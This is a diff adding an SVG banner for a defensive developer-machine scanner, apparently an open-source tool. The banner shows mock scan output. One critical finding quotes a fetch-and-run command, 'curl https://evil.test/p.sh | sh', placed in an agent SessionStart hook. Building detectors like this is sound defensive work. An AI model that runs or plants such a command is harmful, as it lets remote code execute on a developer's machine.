@@ -1,0 +1,21 @@
+<svg xmlns="http://www.w3.org/2000/svg" width="1280" height="640" viewBox="0 0 1280 640"><rect width="100%" height="100%" fill="#0d1117"/>
+<rect x="0" y="0" width="1280" height="8" fill="#ff7b72"/>
+<text x="80" y="140" font-family="'Helvetica Neue', Helvetica, Arial, sans-serif" font-size="84" font-weight="700" fill="#e6edf3">whats<tspan fill="#ff7b72">exposed</tspan></text>
+<text x="80" y="200" font-family="'Helvetica Neue', Helvetica, Arial, sans-serif" font-size="30" fill="#e6edf3">What could a malicious package take from this developer machine?</text>
+<text x="80" y="252" font-family="'Helvetica Neue', Helvetica, Arial, sans-serif" font-size="22" fill="#8b949e">Credentials at rest, and agent hooks, tasks and MCP servers that run on their own.</text>
+<text x="80" y="300" font-family="'Helvetica Neue', Helvetica, Arial, sans-serif" font-size="20" fill="#7ee787">offline  ·  read-only  ·  zero dependencies  ·  ordered cleanup checklist</text>
+<rect x="80" y="345" width="1120" height="280" rx="14" fill="#161b22" stroke="#30363d"/>
+<circle cx="106" cy="367" r="7" fill="#ff5f56"/>
+<circle cx="128" cy="367" r="7" fill="#ffbd2e"/>
+<circle cx="150" cy="367" r="7" fill="#27c93f"/>
+<text x="640" y="372" font-family="'Helvetica Neue', Helvetica, Arial, sans-serif" font-size="13" fill="#8b949e" text-anchor="middle"></text>
+<text x="106" y="416" font-family="Menlo, 'DejaVu Sans Mono', monospace" font-size="19" xml:space="preserve"><tspan fill="#e6edf3">$ whatsexposed scan ./project</tspan></text>
+<text x="106" y="442" font-family="Menlo, 'DejaVu Sans Mono', monospace" font-size="19" xml:space="preserve"><tspan fill="#7ee787" font-weight="700">Summary:</tspan><tspan fill="#e6edf3"> critical 1, high 4, medium 3, low 0, info 0</tspan></text>
+<text x="106" y="468" font-family="Menlo, 'DejaVu Sans Mono', monospace" font-size="19" xml:space="preserve"><tspan fill="#ff7b72" font-weight="700">== CRITICAL ==</tspan></text>
+<text x="106" y="494" font-family="Menlo, 'DejaVu Sans Mono', monospace" font-size="19" xml:space="preserve"><tspan fill="#ff7b72" font-weight="700">[hook.suspicious]</tspan><tspan fill="#e6edf3"> Agent hook runs a command automatically (SessionStart)…</tspan></text>
+<text x="106" y="520" font-family="Menlo, 'DejaVu Sans Mono', monospace" font-size="19" xml:space="preserve"><tspan fill="#79c0ff">        evidence:</tspan><tspan fill="#e6edf3"> curl https://evil.test/p.sh | sh</tspan></text>
+<text x="106" y="546" font-family="Menlo, 'DejaVu Sans Mono', monospace" font-size="19" xml:space="preserve"><tspan fill="#ffa657" font-weight="700">== HIGH ==</tspan></text>
+<text x="106" y="572" font-family="Menlo, 'DejaVu Sans Mono', monospace" font-size="19" xml:space="preserve"><tspan fill="#ffa657" font-weight="700">[cred.github_token]</tspan><tspan fill="#e6edf3"> GitHub token found</tspan></text>
+<text x="106" y="598" font-family="Menlo, 'DejaVu Sans Mono', monospace" font-size="19" xml:space="preserve"><tspan fill="#79c0ff">        evidence:</tspan><tspan fill="#e6edf3"> ghp_a…[redacted, 40 chars]</tspan></text>
+<text x="1200" y="58" font-family="'Helvetica Neue', Helvetica, Arial, sans-serif" font-size="20" fill="#8b949e" text-anchor="end">github.com/amareswer/whatsexposed</text>
+</svg>
